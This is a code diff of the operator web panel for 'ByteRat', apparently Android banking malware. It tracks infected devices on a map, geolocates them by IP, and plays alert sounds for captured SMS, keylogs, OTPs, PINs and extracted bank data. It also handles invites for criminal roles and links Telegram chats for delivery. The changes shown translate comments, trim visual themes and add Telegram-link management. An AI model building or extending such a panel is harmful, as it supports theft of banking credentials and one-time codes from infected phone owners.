     /* ============================================================
-       Tema (light / dark)
+       Theme (light / dark); the toggle is hidden while the panel ships dark
        ============================================================ */
     (function () {
       const html = document.documentElement;
@@ -11801,7 +12044,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
     })();
 
     /* ============================================================
-       Tema do painel (default / skeet)
+       Panel theme (green / red): swaps a class on <html>
        ============================================================ */
     (function () {
       /* ======= STATISTICS ======= */
@@ -11828,7 +12071,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
         let _lfMap = null;
         let _lfMarkers = [];
         let _lastRenderList = [];
-        // _geoCache[id] = null (não) | 'pending' | { lat, lng, country }
+        // _geoCache[id] = null (no geo) | 'pending' | { lat, lng, country }
         const _geoCache = {};
 
         function initLeafMap() {
@@ -11917,7 +12160,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
         function renderStats(list) {
           if (!list) return;
           _lastRenderList = list;
-          autoGeo(list); // geolocalização em segundo plano dispositivos por IP se locationData ainda não
+          autoGeo(list); // background geolocation by IP for devices with no locationData yet
           const online  = list.filter(d => d.online).length;
           const offline = list.length - online;
 
@@ -12000,8 +12243,8 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
             // in separate rows below the map so they are not lost.
             noGeoList.sort(function(a, b) { return (a.id || '').localeCompare(b.id || ''); });
             noGeoList.forEach(function(d, i) {
-              const lat = -36 - Math.floor(i / 12) * 8;   // linhas por 12 dispositivos
-              const lng = -165 + (i % 12) * 30;           // espaçamento por largura do mapa
+              const lat = -36 - Math.floor(i / 12) * 8;   // rows of 12 devices each
+              const lng = -165 + (i % 12) * 30;           // spacing scaled to the map width
               addMarker(d, lat, lng, true);
             });
 
@@ -12074,26 +12317,20 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
       /* ======= PANEL THEME ======= */
       const html = document.documentElement;
 
-      const CUSTOM_THEMES = ['skeet', 'terminal', 'cyber', 'crimson', 'midnight'];
+      // Only two visual themes ship: green (skeet) and red (crimson).
+      const CUSTOM_THEMES = ['skeet', 'crimson'];
+
+      function normalizePanelTheme(theme) {
+        return theme === 'crimson' ? 'crimson' : 'skeet';
+      }
 
       function applyPanelTheme(theme) {
+        theme = normalizePanelTheme(theme);
         // remove every custom class, then apply the selected one
         CUSTOM_THEMES.forEach(t => html.classList.remove(t));
-        const isCustom = CUSTOM_THEMES.includes(theme);
-        if (isCustom) {
-          html.classList.add(theme, 'dark');
-        } else {
-          const saved = localStorage.getItem('theme');
-          const prefersDark = window.matchMedia('(prefers-color-scheme: dark)').matches;
-          if ((saved || (prefersDark ? 'dark' : 'light')) === 'dark') {
-            html.classList.add('dark');
-          } else {
-            html.classList.remove('dark');
-          }
-        }
-        // themeToggle is only needed in default
+        html.classList.add(theme, 'dark');
         const btn = document.getElementById('themeToggle');
-        if (btn) btn.hidden = isCustom;
+        if (btn) btn.hidden = true;
         // Refresh the active label state
         document.querySelectorAll('.panel-theme-opt').forEach(opt => {
           const active = opt.dataset.theme === theme;
@@ -12104,7 +12341,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
       }
 
       // initialization
-      const savedPanel = localStorage.getItem('panelTheme') || 'default';
+      const savedPanel = localStorage.getItem('panelTheme') || 'skeet';
       applyPanelTheme(savedPanel);
 
       // Theme change through the radio buttons
@@ -12118,7 +12355,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
 
 
     /* ============================================================
-       Imagem de fundo + desfoque + vidro
+       Background image + blur + glass
        ============================================================ */
     (function () {
       const bgLayer = document.getElementById('bgLayer');
@@ -12146,7 +12383,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
         }
       }
 
-      // Restaurar de localStorage
+      // Restore the saved background from localStorage
       try {
         const savedUrl = localStorage.getItem('bgUrl');
         const savedBlur = parseInt(localStorage.getItem('bgBlur') || '0', 10);
@@ -12189,16 +12426,16 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
     connect();
 
     /* ============================================================
-       Sonoros notificações
+       Notification sounds
        ============================================================
-       Finalidade por tamanho de arquivo:
-         7.mp3  28 KB ~1.8s — SMS recebida (curto ping)
-         2.mp3  33 KB ~2.1s — keylog / eventos em segundo plano
-         4.mp3  47 KB ~2.9s — dispositivo conectou
-         6.mp3  64 KB ~4.0s — OTP capturado
-         3.mp3  74 KB ~4.6s — PIN capturado
-         1.mp3  88 KB ~5.5s — banco extraído
-         5.mp3  92 KB ~5.8s — dispositivo desconectou
+       Clip picked by file size, so the ringing time matches severity:
+         7.mp3  28 KB ~1.8s — SMS received (short ping)
+         2.mp3  33 KB ~2.1s — keylog / background events
+         4.mp3  47 KB ~2.9s — device connected
+         6.mp3  64 KB ~4.0s — OTP captured
+         3.mp3  74 KB ~4.6s — PIN captured
+         1.mp3  88 KB ~5.5s — bank data extracted
+         5.mp3  92 KB ~5.8s — device disconnected
     ============================================================ */
     (function () {
       let muted = localStorage.getItem('soundMuted') === '1';
@@ -12247,7 +12484,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
       }
 
       const _origConnect = connect;
-      window._soundPlay = play; // externo chamada: play(soundKey) — cooldown 2.5s per key
+      window._soundPlay = play; // external entry point: play(soundKey) — 2.5s cooldown per key
 
       // Device online-state tracking for connect/disconnect sounds.
       const _deviceOnline = {};
@@ -12369,48 +12606,26 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
     });
 
     /* ============================================================
-       ByteRat — Controle de convites e geração de passe PNG
+       ByteRat — invite control and PNG pass generation
        ============================================================ */
     window._lastInvitesMap = {};
     let _activeModalInvite = null;
-    let _modalCurrentTheme = 'default';
+    let _modalCurrentTheme = 'skeet';
 
     function roleNameRu(r) {
       return { worker: 'Worker', vbiver: 'Bivador', admin: 'Administrador' }[r] || r;
     }
 
     function themeBadgeHtml(theme) {
-      theme = theme || 'default';
-      if (theme === 'skeet') {
-        return '<span class="badge" style="background:rgba(161,201,53,0.12); color:#a1c935; border:1px solid rgba(161,201,53,0.3); display:inline-flex; align-items:center; gap:4px; font-weight:700;">' +
-          '<svg viewBox="0 0 24 24" width="11" height="11" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="12" cy="12" r="8"/><line x1="12" y1="2" x2="12" y2="6"/><line x1="12" y1="18" x2="12" y2="22"/><line x1="2" y1="12" x2="6" y2="12"/><line x1="18" y1="12" x2="22" y2="12"/></svg>' +
-          'Skeet</span>';
-      }
-      if (theme === 'cyber') {
-        return '<span class="badge" style="background:rgba(252,238,10,0.12); color:#fcee0a; border:1px solid rgba(252,238,10,0.3); display:inline-flex; align-items:center; gap:4px; font-weight:700;">' +
-          '<svg viewBox="0 0 24 24" width="11" height="11" fill="none" stroke="currentColor" stroke-width="2.5"><polygon points="13 2 3 14 12 14 11 22 21 10 12 10 13 2"/></svg>' +
-          'Cyber</span>';
-      }
-      if (theme === 'terminal') {
-        return '<span class="badge" style="background:rgba(34,197,94,0.12); color:#22c55e; border:1px solid rgba(34,197,94,0.3); display:inline-flex; align-items:center; gap:4px; font-weight:700;">' +
-          '<svg viewBox="0 0 24 24" width="11" height="11" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="4 17 10 11 4 5"/><line x1="12" y1="19" x2="20" y2="19"/></svg>' +
-          'Terminal</span>';
-      }
       if (theme === 'crimson') {
         return '<span class="badge" style="background:rgba(239,68,68,0.12); color:#ef4444; border:1px solid rgba(239,68,68,0.3); display:inline-flex; align-items:center; gap:4px; font-weight:700;">' +
           '<svg viewBox="0 0 24 24" width="11" height="11" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M12 2l3.09 6.26L22 9.27l-5 4.87 1.18 6.88L12 17.77l-6.18 3.25L7 14.14 2 9.27l6.91-1.01L12 2z"/></svg>' +
-          'Crimson</span>';
+          'Vermelho</span>';
       }
-      if (theme === 'midnight') {
-        return '<span class="badge" style="background:rgba(56,189,248,0.12); color:#38bdf8; border:1px solid rgba(56,189,248,0.3); display:inline-flex; align-items:center; gap:4px; font-weight:700;">' +
-          '<svg viewBox="0 0 24 24" width="11" height="11" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"/></svg>' +
-          'Midnight</span>';
-      }
-      return '<span class="badge" style="background:rgba(99,102,241,0.12); color:#818cf8; border:1px solid rgba(99,102,241,0.3); display:inline-flex; align-items:center; gap:4px; font-weight:700;">' +
-        '<svg viewBox="0 0 24 24" width="11" height="11" fill="none" stroke="currentColor" stroke-width="2.5"><polygon points="6 3 18 3 22 9 12 21 2 9 6 3"/></svg>' +
-        'Default</span>';
+      return '<span class="badge" style="background:rgba(161,201,53,0.12); color:#a1c935; border:1px solid rgba(161,201,53,0.3); display:inline-flex; align-items:center; gap:4px; font-weight:700;">' +
+        '<svg viewBox="0 0 24 24" width="11" height="11" fill="none" stroke="currentColor" stroke-width="2.5"><circle cx="12" cy="12" r="8"/><line x1="12" y1="2" x2="12" y2="6"/><line x1="12" y1="18" x2="12" y2="22"/><line x1="2" y1="12" x2="6" y2="12"/><line x1="18" y1="12" x2="22" y2="12"/></svg>' +
+        'Verde</span>';
     }
-
     // Vector icon drawing helpers on Canvas (no OS emoji)
     function drawVectorDiamond(ctx, cx, cy, size, color) {
       ctx.save();
@@ -12518,7 +12733,8 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
       canvas.width = W;
       canvas.height = H;
 
-      const theme = requestedTheme || (data && data.theme) || _modalCurrentTheme || 'default';
+      let theme = requestedTheme || (data && data.theme) || _modalCurrentTheme || 'skeet';
+      theme = theme === 'crimson' ? 'crimson' : 'skeet';
 
       let bgC1 = '#06070c', bgC2 = '#0b0e18', bgC3 = '#080912';
       let accentCol = '#6366f1', glowCol1 = 'rgba(99, 102, 241, 0.28)', glowCol2 = 'rgba(6, 182, 212, 0.22)';
@@ -12531,30 +12747,12 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
         textAcc = '#a1c935'; bracketCol = '#a1c935';
         headerTag = 'SKEET // ByteRat PRIVATE ACCESS';
         vipTag = 'SKEET VERIFIED • ByteRat VIP';
-      } else if (theme === 'cyber') {
-        bgC1 = '#06070a'; bgC2 = '#0d0f17'; bgC3 = '#080a11';
-        accentCol = '#fcee0a'; glowCol1 = 'rgba(252, 238, 10, 0.25)'; glowCol2 = 'rgba(0, 240, 255, 0.22)';
-        textAcc = '#fcee0a'; bracketCol = '#00f0ff';
-        headerTag = 'CYBERNETIC SYNDICATE // HIGH-SECURITY TOKEN';
-        vipTag = 'NIGHT CITY ACCESS • ELITE';
-      } else if (theme === 'terminal') {
-        bgC1 = '#030704'; bgC2 = '#071209'; bgC3 = '#040905';
-        accentCol = '#22c55e'; glowCol1 = 'rgba(34, 197, 94, 0.3)'; glowCol2 = 'rgba(16, 185, 129, 0.2)';
-        textAcc = '#4ade80'; bracketCol = '#22c55e';
-        headerTag = 'SYSTEM ROOT PRIVILEGES // ENCRYPTED ACCESS PASS';
-        vipTag = 'ROOT AUTHENTICATED';
       } else if (theme === 'crimson') {
         bgC1 = '#0a0305'; bgC2 = '#16070b'; bgC3 = '#0c0406';
         accentCol = '#ef4444'; glowCol1 = 'rgba(239, 68, 68, 0.32)'; glowCol2 = 'rgba(185, 28, 28, 0.24)';
         textAcc = '#f87171'; bracketCol = '#ef4444';
         headerTag = 'CRIMSON SYNDICATE // BLOODLINE RESTRICTED ACCESS';
         vipTag = 'CRIMSON ELITE • ByteRat VIP';
-      } else if (theme === 'midnight') {
-        bgC1 = '#020510'; bgC2 = '#060f29'; bgC3 = '#030818';
-        accentCol = '#38bdf8'; glowCol1 = 'rgba(56, 189, 248, 0.32)'; glowCol2 = 'rgba(2, 132, 199, 0.24)';
-        textAcc = '#7dd3fc'; bracketCol = '#38bdf8';
-        headerTag = 'MIDNIGHT OCEAN // SUB-ZERO ENCRYPTED PASS';
-        vipTag = 'DEEP SECURE • ByteRat VIP';
       }
 
       // 1. Deep dark background
@@ -12706,7 +12904,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
       drawCanvasRoundRect(ctx, codeBoxX, codeBoxY, codeBoxW, codeBoxH, 14);
       ctx.fill(); ctx.stroke();
 
-      // Convite-código
+      // Invite code string
       ctx.font = '800 36px "JetBrains Mono", Consolas, monospace';
       ctx.fillStyle = textAcc;
       ctx.shadowColor = glowCol1;
@@ -12736,21 +12934,17 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
         { type: 'crosshair', label: 'SUPORTE 24/7', col: '#f59e0b' }
       ];
 
-      if (theme === 'skeet') {
-        perks[0].col = '#a1c935'; perks[1].col = '#4ade80'; perks[2].col = '#38bdf8'; perks[3].col = '#facc15';
-      } else if (theme === 'terminal') {
-        perks[0].col = '#4ade80'; perks[1].col = '#22c55e'; perks[2].col = '#86efac'; perks[3].col = '#a3e635';
-      } else if (theme === 'crimson') {
+      if (theme === 'crimson') {
         perks[0].col = '#ef4444'; perks[1].col = '#f87171'; perks[2].col = '#fb7185'; perks[3].col = '#f59e0b';
-      } else if (theme === 'midnight') {
-        perks[0].col = '#38bdf8'; perks[1].col = '#7dd3fc'; perks[2].col = '#60a5fa'; perks[3].col = '#34d399';
+      } else {
+        perks[0].col = '#a1c935'; perks[1].col = '#4ade80'; perks[2].col = '#38bdf8'; perks[3].col = '#facc15';
       }
 
       let pStartX = boxX + 40;
       for (const p of perks) {
         ctx.font = '700 12px "Plus Jakarta Sans", -apple-system, sans-serif';
         const txtW = ctx.measureText(p.label).width;
-        const pw = txtW + 48; // lugar sob ícone vetorial
+        const pw = txtW + 48; // room for the vector icon
         ctx.fillStyle = 'rgba(255, 255, 255, 0.04)';
         ctx.strokeStyle = 'rgba(255, 255, 255, 0.08)';
         drawCanvasRoundRect(ctx, pStartX, perksY, pw, 36, 8);
@@ -12803,7 +12997,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
 
     function openInviteCardModal(inv) {
       _activeModalInvite = inv;
-      _modalCurrentTheme = inv.theme || 'default';
+      _modalCurrentTheme = inv.theme === 'crimson' ? 'crimson' : 'skeet';
       const modal = document.getElementById('inviteCardModal');
       const canvas = document.getElementById('modalInviteCanvas');
       const sub = document.getElementById('modalInviteSub');
@@ -13033,6 +13227,60 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
       }
     }
 
+    async function loadTgLinks() {
+      const wrap = document.getElementById('tgLinksTable');
+      if (!wrap) return;
+      try {
+        const res = await fetch('/api/telegram/links');
+        if (!res.ok) {
+          wrap.innerHTML = '<span class="sms-note">Disponível somente proprietário</span>';
+          return;
+        }
+        const list = await res.json();
+        if (!list || list.length === 0) {
+          wrap.innerHTML = '<span class="sms-note">Nenhum chat vinculado.</span>';
+          return;
+        }
+        const when = (sec) => sec ? new Date(sec * 1000).toLocaleString('pt-BR') : '—';
+        let html = '<table class="data-table"><thead><tr>' +
+          '<th>Usuário</th><th>Chat</th><th>Vinculado em</th><th>Último envio</th><th>Ações</th>' +
+          '</tr></thead><tbody>';
+        for (const l of list) {
+          html += `<tr>
+            <td><strong>${esc(l.login)}</strong><br><span class="sms-note">${esc(l.nick || '')}</span></td>
+            <td>${l.username ? '@' + esc(l.username) : esc(l.chat_id)}</td>
+            <td><span class="sms-note">${when(l.bound_at)}</span></td>
+            <td><span class="sms-note">${when(l.last_delivery)}</span></td>
+            <td><button class="btn btn-mini btn-danger" data-tg-revoke="${esc(l.user_id)}">Revogar</button></td>
+          </tr>`;
+        }
+        html += '</tbody></table>';
+        wrap.innerHTML = html;
+      } catch (err) {
+        wrap.innerHTML = `<span class="sms-note">Erro carregamento: ${esc(err.message)}</span>`;
+      }
+    }
+
+    const tgLinksTable = document.getElementById('tgLinksTable');
+    if (tgLinksTable) {
+      tgLinksTable.addEventListener('click', async (e) => {
+        const btn = e.target.closest('[data-tg-revoke]');
+        if (!btn) return;
+        const id = btn.dataset.tgRevoke;
+        if (!confirm('Revogar o chat deste usuário?')) return;
+        btn.disabled = true;
+        try {
+          const res = await fetch('/api/telegram/links/' + encodeURIComponent(id), { method: 'DELETE' });
+          if (!res.ok) throw new Error('Falha ao revogar');
+          await loadTgLinks();
+          await loadTgBind();
+        } catch (err) {
+          alert(err.message);
+          btn.disabled = false;
+        }
+      });
+    }
+
     // Invite creation form handler
     const createInviteForm = document.getElementById('createInviteForm');
     if (createInviteForm) {
@@ -13042,7 +13290,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
         if (errEl) errEl.style.display = 'none';
 
         const role = document.getElementById('invRole').value;
-        const theme = document.getElementById('invTheme') ? document.getElementById('invTheme').value : 'default';
+        const theme = document.getElementById('invTheme') ? document.getElementById('invTheme').value : 'skeet';
         const maxUses = parseInt(document.getElementById('invMaxUses').value, 10);
         const expiresInDays = parseInt(document.getElementById('invExpiresDays').value, 10);
         const note = document.getElementById('invNote').value.trim();
@@ -13130,7 +13378,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
       modalThemeSwitch.addEventListener('click', (e) => {
         const btn = e.target.closest('.modal-theme-btn');
         if (!btn || !_activeModalInvite) return;
-        _modalCurrentTheme = btn.dataset.theme || 'default';
+        _modalCurrentTheme = btn.dataset.theme === 'crimson' ? 'crimson' : 'skeet';
         updateModalThemeButtons(_modalCurrentTheme);
         const canvas = document.getElementById('modalInviteCanvas');
         renderInviteCardOnCanvas(canvas, _activeModalInvite, _modalCurrentTheme);
@@ -13160,7 +13408,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
         const canvas = document.getElementById('modalInviteCanvas');
         if (!canvas) return;
         const code = (_activeModalInvite ? _activeModalInvite.code : 'pass').replace(/[^a-zA-Z0-9_-]/g, '');
-        const th = _modalCurrentTheme || 'default';
+        const th = _modalCurrentTheme || 'skeet';
         const a = document.createElement('a');
         a.download = `byterat_invite_${th}_${code}.png`;
         a.href = canvas.toDataURL('image/png');
@@ -13192,7 +13440,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
     if (modalCopyLinkBtn) {
       modalCopyLinkBtn.addEventListener('click', () => {
         if (!_activeModalInvite) return;
-        const th = _modalCurrentTheme || 'default';
+        const th = _modalCurrentTheme || 'skeet';
         const link = window.location.origin + '/invite?code=' + encodeURIComponent(_activeModalInvite.code) + '&theme=' + encodeURIComponent(th);
         navigator.clipboard.writeText(link).then(() => {
           alert('Link em convite copiada:\n' + link);
@@ -13256,6 +13504,11 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
         }
       }
     });
+
+    // Start routing only after every declaration above, so an initial #debug
+    // or #settings hash cannot read a later let/const in the TDZ.
+    window.addEventListener('hashchange', route);
+    route();
   </script>
 </body>
 </html>
